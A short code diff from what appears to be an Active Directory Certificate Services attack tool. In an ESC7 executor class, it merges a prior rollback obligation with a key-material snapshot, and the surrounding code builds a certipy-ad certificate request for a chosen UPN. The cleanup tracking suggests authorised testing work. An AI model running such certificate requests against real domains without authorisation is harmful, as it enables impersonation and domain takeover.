@@ -103,7 +103,12 @@ class ADCSESC7PendingExecutor(ADCSRequestExecutor):
 
         auth = self._op_auth_argv(cfg)
         common = [*auth, "-dc-ip", cfg.dc_ip, "-ca", v["ca"], "-target", v["ca_host"]]
-        ctx._pending_teardown = key_material_obligation(run_dir, ca=v["ca"], run_dir=str(run_dir))
+        # A caller may have registered a CA-role rollback before entering this
+        # request path. Keep that obligation alongside the key snapshot.
+        ctx._pending_teardown = {
+            **(ctx._pending_teardown or {}),
+            **key_material_obligation(run_dir, ca=v["ca"], run_dir=str(run_dir)),
+        }
         mutation["applied"] = True  # a request may be entered in the CA database
         argv = ["certipy-ad", "req", *common, "-template", v["template"], "-upn", upn]
         if v.get("ldap_scheme"):
